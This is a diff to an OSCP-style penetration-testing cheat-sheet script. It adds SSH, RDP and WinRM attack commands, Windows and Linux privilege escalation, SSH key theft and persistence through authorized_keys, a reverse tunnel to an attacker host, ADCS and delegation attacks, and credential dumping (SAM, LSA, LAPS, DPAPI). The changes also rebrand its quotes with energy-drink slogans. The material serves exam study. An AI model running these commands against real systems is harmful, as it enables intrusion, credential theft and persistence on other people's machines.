@@ -1,7 +1,8 @@
 #!/usr/bin/env bash
 #=============================================================================
 #  🐺 The Husky Hacker — Methodology
-#  "I still don't know what I am doing." — TheHuskyHacker
+#  "If you're not enumerating, you're just guessing." — TheHuskyHacker
+#  Based on PEN-200 / OSCP Courseware
 #  Author: Aaron Gaddis (@TheHuskyHacker)
 #  https://github.com/TheHuskyHacker
 #=============================================================================
@@ -40,7 +41,7 @@ EOF
   echo -e "${RST}"
 }
 
-pause() { echo -e "\n${DIM}  [Press ENTER to continue — the pack moves together 🐺]${RST}"; read -r; }
+pause() { echo -e "\n${DIM}  [Press ENTER — grab a Monster and keep hunting 🐺⚡]${RST}"; read -r; }
 
 section() {
   echo -e "\n${BLU}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RST}"
@@ -89,7 +90,7 @@ phase_enum() {
   cmd "Enum4linux" "enum4linux -a \$IP"
   cmd "SMBclient list shares" "smbclient -L //\$IP -N"
   cmd "SMBmap permissions" "smbmap -H \$IP"
-  cmd "CrackMapExec shares" "crackmapexec smb \$IP --shares"
+  cmd "NetExec shares" "nxc smb \$IP --shares"
   cmd "Nmap SMB vulns" "nmap --script=smb-vuln* \$IP"
   cmd "RPC null session" "rpcclient -U '' -N \$IP"
 
@@ -114,11 +115,35 @@ phase_enum() {
   cmd "LDAP anonymous bind" "ldapsearch -x -H ldap://\$IP -b 'dc=domain,dc=com'"
 
   echo ""
+  echo -e "  ${DIM}── SSH (22) ──${RST}"
+  cmd "Banner grab" "nc -nv \$IP 22"
+  cmd "SSH login" "ssh user@\$IP"
+  cmd "SSH with key" "ssh -i id_rsa user@\$IP"
+  cmd "SSH key permissions" "chmod 600 id_rsa"
+  cmd "Brute force SSH" "hydra -l <user> -P <wordlist> \$IP ssh"
+  cmd "Enum auth methods" "ssh -o PreferredAuthentications=none user@\$IP"
+  cmd "SSH legacy algos" "ssh -oKexAlgorithms=+diffie-hellman-group1-sha1 -oHostKeyAlgorithms=+ssh-rsa user@\$IP"
+  cmd "Grab SSH host key" "ssh-keyscan \$IP"
+
+  echo ""
+  echo -e "  ${DIM}── RDP (3389) ──${RST}"
+  cmd "RDP connect" "xfreerdp /u:<user> /p:<pass> /v:\$IP"
+  cmd "RDP with hash" "xfreerdp /u:<user> /pth:<ntlm> /v:\$IP"
+  cmd "RDP drive mount" "xfreerdp /u:<user> /p:<pass> /v:\$IP /drive:share,/tmp"
+  cmd "Nmap RDP check" "nmap --script rdp-ntlm-info -p 3389 \$IP"
+
+  echo ""
+  echo -e "  ${DIM}── WinRM (5985/5986) ──${RST}"
+  cmd "Evil-WinRM" "evil-winrm -i \$IP -u <user> -p <pass>"
+  cmd "Evil-WinRM + hash" "evil-winrm -i \$IP -u <user> -H <ntlm>"
+  cmd "NetExec WinRM check" "nxc winrm \$IP -u <user> -p <pass>"
+
+  echo ""
   tip "Always check: searchsploit <service> <version>"
   tip "Save all output: script -a enum_\$IP.log"
   warn "Don't forget UDP — it's how you miss SNMP & TFTP"
   echo ""
-  echo -e "  ${CYN}\"Enumerate harder. The answer is in the output you didn't read.\" — TheHuskyHacker${RST}"
+  echo -e "  ${CYN}\"Enumerate harder. UNLEASH THE BEAST. 🐺⚡\" — TheHuskyHacker x Monster Energy${RST}"
   pause
 }
 
@@ -184,7 +209,7 @@ phase_exploit() {
   cmd "Compile for Linux" "gcc exploit.c -o exploit"
   tip "Always read exploit code before running — fix IPs, ports, offsets"
   echo ""
-  echo -e "  ${CYN}\"Read the exploit before you run it or you deserve what happens.\" — TheHuskyHacker${RST}"
+  echo -e "  ${CYN}\"Crack another Monster and read the exploit before you run it. 🐺🥤\" — TheHuskyHacker${RST}"
 
   echo ""
   echo -e "  ${MAG}[ 2.5 ] Reverse Shells & Listeners${RST}\n"
@@ -233,6 +258,12 @@ phase_privesc() {
   cmd "JuicyPotato" "JuicyPotato.exe -l 1337 -p cmd.exe -a \"/c <cmd>\" -t *"
   cmd "Saved creds run" "runas /savecred /user:admin cmd.exe"
   cmd "MSI exploit" "msiexec /quiet /qn /i evil.msi"
+  cmd "Unquoted service" "wmic service get name,pathname | findstr /v /i \"C:\\Windows\""
+  cmd "Registry autoruns" "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"
+  cmd "Scheduled tasks" "schtasks /query /fo LIST /v"
+  cmd "DLL hijacking" "Procmon → find missing DLLs → replace with payload"
+  cmd "Token impersonation" "incognito.exe list_tokens -u"
+  cmd "SeBackupPrivilege" "robocopy /B C:\\Windows\\NTDS . ntds.dit"
   tip "SeImpersonate → Potato family (PrintSpoofer, GodPotato, JuicyPotato)"
   tip "Check service permissions: accesschk.exe /accepteula -uwcqv <user> <svc>"
 
@@ -260,10 +291,26 @@ phase_privesc() {
   cmd "Writable cron" "Replace cron script with reverse shell"
   cmd "Writable /etc/passwd" "echo 'root2:$(openssl passwd pass123):0:0::/root:/bin/bash' >> /etc/passwd"
   cmd "Kernel exploits" "DirtyPipe, PwnKit — match uname -r"
+  cmd "NFS no_root_squash" "showmount -e \$IP → mount, create SUID shell"
+  cmd "Docker escape" "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
   tip "GTFOBins.github.io — SUID/sudo/capabilities reference"
   tip "husky-privesc covers both Windows & Linux enumeration"
+
   echo ""
-  echo -e "  ${CYN}\"SeImpersonate is basically an invitation. RSVP with a Potato.\" — TheHuskyHacker${RST}"
+  echo -e "  ${DIM}── SSH Post-Exploit ──${RST}"
+  cmd "Grab SSH keys" "find / -name id_rsa -o -name id_ed25519 2>/dev/null"
+  cmd "Grab authorized_keys" "cat ~/.ssh/authorized_keys"
+  cmd "SSH agent hijack" "SSH_AUTH_SOCK=/tmp/ssh-*/agent.* ssh-add -l"
+  cmd "Add your key" "echo '<your_pub_key>' >> ~/.ssh/authorized_keys"
+  cmd "SSH as another user" "ssh -i /home/<user>/.ssh/id_rsa <user>@localhost"
+  cmd "SSH port forward" "ssh -L <local>:127.0.0.1:<remote> user@\$IP"
+  cmd "SSH dynamic SOCKS" "ssh -D 1080 user@\$IP"
+  cmd "SSH reverse tunnel" "ssh -R <remote>:127.0.0.1:<local> user@<attacker>"
+  cmd "sshpass login" "sshpass -p '<password>' ssh user@\$IP"
+  cmd "SSH escape shell" "~C (then -L or -D for live tunnel)"
+  tip "Always check /home/*/.ssh/ and /root/.ssh/ for keys"
+  echo ""
+  echo -e "  ${CYN}\"SeImpersonate? That's just Monster giving you wings. Potato it up. 🥔⚡\" — TheHuskyHacker${RST}"
   pause
 }
 
@@ -289,7 +336,7 @@ phase_pivot() {
   cmd "Add route (attacker)" "sudo ip route add <internal_net>/24 dev ligolo"
   cmd "Add listener (revshell)" "listener_add --addr 0.0.0.0:<port> --to 127.0.0.1:<port> --tcp"
   tip "Ligolo is exam-friendly — no SOCKS config needed!"
-  echo -e "  ${CYN}\"If the network has another subnet, you're not done yet.\" — TheHuskyHacker${RST}"
+  echo -e "  ${CYN}\"Another subnet? Reload the Monster. The husky smells more targets. 🐺🔥\" — TheHuskyHacker${RST}"
 
   echo ""
   echo -e "  ${MAG}[ 4.3 ] SSH Tunneling${RST}\n"
@@ -373,14 +420,14 @@ phase_ad() {
   cmd "AtExec" "impacket-atexec <domain>/<user>:<pass>@<target> <cmd>"
   cmd "Evil-WinRM" "evil-winrm -i <target> -u <user> -p <pass>"
   cmd "RDP" "xfreerdp /u:<user> /p:<pass> /v:<target>"
-  cmd "CrackMapExec exec" "crackmapexec smb <range> -u <user> -p <pass> -x 'whoami'"
+  cmd "NetExec exec" "nxc smb <range> -u <user> -p <pass> -x 'whoami'"
   cmd "PS remoting" "Enter-PSSession -ComputerName <target>"
 
   echo ""
   echo -e "  ${DIM}── Pass-the-Hash ──${RST}"
   cmd "PtH PsExec" "impacket-psexec <domain>/<user>@<target> -hashes :<ntlm>"
   cmd "PtH Evil-WinRM" "evil-winrm -i <target> -u <user> -H <ntlm>"
-  cmd "PtH CrackMapExec" "crackmapexec smb <target> -u <user> -H <ntlm>"
+  cmd "PtH NetExec" "nxc smb <target> -u <user> -H <ntlm>"
   cmd "Responder capture" "responder -I <interface>"
   cmd "NTLM relay" "impacket-ntlmrelayx -t <target> -smb2support"
 
@@ -397,6 +444,34 @@ phase_ad() {
   cmd "GenericAll → reset pw" "Set-DomainUserPassword -Identity <target> -AccountPassword (ConvertTo-SecureString '<pass>' -AsPlainText -Force)"
   cmd "GenericWrite → SPN" "Set-DomainObject -Identity <target> -SET @{serviceprincipalname='fake/spn'}"
   cmd "WriteDACL → add to grp" "Add-DomainGroupMember -Identity 'Domain Admins' -Members <user>"
+
+  echo ""
+  echo -e "  ${MAG}[ 5.6 ] ADCS Attacks${RST}\n"
+  cmd "Certipy find vulns" "certipy find -u <user>@<domain> -p <pass> -dc-ip <dc> -vulnerable"
+  cmd "Certipy ESC1" "certipy req -u <user>@<domain> -p <pass> -ca <CA> -template <vuln-tmpl> -upn administrator@<domain>"
+  cmd "Certipy auth w/ cert" "certipy auth -pfx admin.pfx -dc-ip <dc>"
+  cmd "Certify find (Win)" ".\\Certify.exe find /vulnerable"
+  cmd "Certify request (Win)" ".\\Certify.exe request /ca:<CA> /template:<tmpl> /altname:administrator"
+  tip "ADCS ESC1-ESC8 — if certs are misconfigured, it's often game over"
+
+  echo ""
+  echo -e "  ${MAG}[ 5.7 ] Token & Delegation${RST}\n"
+  cmd "Unconstrained deleg" "Get-DomainComputer -Unconstrained"
+  cmd "Constrained deleg" "Get-DomainComputer -TrustedToAuth"
+  cmd "RBCD attack" "impacket-rbcd <domain>/<user>:<pass> -delegate-to <target>\\$ -delegate-from <controlled>\\$ -dc-ip <dc> -action write"
+  cmd "S4U2Self/Proxy" "impacket-getST -spn <service>/<target> -impersonate Administrator <domain>/<user>:<pass>"
+  cmd "Token impersonation" "incognito.exe list_tokens -u && incognito.exe execute -c \"<domain>\\<user>\" cmd.exe"
+
+  echo ""
+  echo -e "  ${MAG}[ 5.8 ] Credential Harvesting${RST}\n"
+  cmd "LAPS password" "Get-ADComputer -Filter * -Properties ms-Mcs-AdmPwd | Select-Object Name, ms-Mcs-AdmPwd"
+  cmd "LAPS via nxc" "nxc ldap <dc> -u <user> -p <pass> -M laps"
+  cmd "gMSA password" "nxc ldap <dc> -u <user> -p <pass> --gmsa"
+  cmd "DPAPI creds" "mimikatz \"dpapi::cred /in:C:\\...\\Credentials\\<guid>\""
+  cmd "SAM dump" "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM system.bak"
+  cmd "Extract SAM" "impacket-secretsdump -sam sam.bak -system system.bak LOCAL"
+  cmd "LSA secrets" "mimikatz \"lsadump::secrets\""
+  cmd "WiFi passwords" "netsh wlan show profiles && netsh wlan show profile <name> key=clear"
   pause
 }
 
@@ -410,8 +485,8 @@ phase_passwords() {
   cmd "Hydra FTP" "hydra -l <user> -P <wordlist> \$IP ftp"
   cmd "Hydra RDP" "hydra -l <user> -P <wordlist> \$IP rdp"
   cmd "Hydra HTTP POST" "hydra -l <user> -P <wl> \$IP http-post-form '/login:user=^USER^&pass=^PASS^:F=invalid'"
-  cmd "CrackMapExec spray" "crackmapexec smb \$IP -u <user> -p <wordlist>"
-  cmd "CrackMapExec WinRM" "crackmapexec winrm \$IP -u users.txt -p passwords.txt"
+  cmd "NetExec SMB spray" "nxc smb \$IP -u <user> -p <wordlist>"
+  cmd "NetExec WinRM spray" "nxc winrm \$IP -u users.txt -p passwords.txt"
   cmd "Evil-WinRM shell" "evil-winrm -i \$IP -u <user> -p <pass>"
   cmd "Kerbrute user enum" "kerbrute userenum -d <domain> --dc <dc> users.txt"
   cmd "Kerbrute spray" "kerbrute passwordspray -d <domain> --dc <dc> users.txt <password>"
@@ -474,7 +549,7 @@ quick_ref() {
   banner
   section "🎯 QUICK REFERENCE — Exam Day Checklist"
 
-  echo -e "  ${CYN}\"You didn't come this far to only come this far.\" — TheHuskyHacker${RST}"
+  echo -e "  ${CYN}\"24 hours. Unlimited Monsters. The husky doesn't sleep until it's done. 🐺⚡\" — TheHuskyHacker${RST}"
   echo ""
   echo -e "  ${YEL}1.${RST}  Scan ALL ports on EVERY target  ${DIM}(rustscan -a \$IP -- -sC -sV)${RST}"
   echo -e "  ${YEL}2.${RST}  Don't forget UDP                ${DIM}(nmap -sU --top-ports 100 \$IP)${RST}"
@@ -501,8 +576,8 @@ quick_ref() {
   tip "Sleep if you need to — 24 hours is long enough"
   tip "Run husky-privesc on every foothold — it catches what you miss"
   echo ""
-  echo -e "  ${CYN}\"Trust the process. Enumerate. Exploit. Escalate. Repeat.\"${RST}"
-  echo -e "  ${CYN}\"The pack doesn't quit.\" — TheHuskyHacker 🐺${RST}"
+  echo -e "  ${CYN}\"Trust the process. Enumerate. Exploit. Escalate. Chug Monster. Repeat.\"${RST}"
+  echo -e "  ${CYN}\"The pack runs on caffeine and pure chaos. LFG 🐺⚡\" — TheHuskyHacker${RST}"
   pause
 }
 
@@ -510,7 +585,7 @@ quick_ref() {
 main_menu() {
   while true; do
     banner
-    echo -e "  ${BLD}${WHT}What are we hunting today? 🐺${RST}\n"
+    echo -e "  ${BLD}${WHT}What are we hunting today? Monster fueled, husky approved. 🐺⚡${RST}\n"
     echo -e "  ${GRN}[1]${RST}  🔍 Enumeration"
     echo -e "  ${GRN}[2]${RST}  💥 Exploitation"
     echo -e "  ${GRN}[3]${RST}  ⬆️  Privilege Escalation"
@@ -534,7 +609,7 @@ main_menu() {
       q|Q)
         echo ""
         echo -e "  ${CYN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RST}"
-        echo -e "  ${BLD}${WHT}  The hunt is never over. Stay sharp. 🐺${RST}"
+        echo -e "  ${BLD}${WHT}  The hunt is never over. Stay caffeinated. Stay dangerous. 🐺⚡${RST}"
         echo -e "  ${DIM}  github.com/TheHuskyHacker | oscpguide.com${RST}"
         echo -e "  ${CYN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RST}"
         echo ""
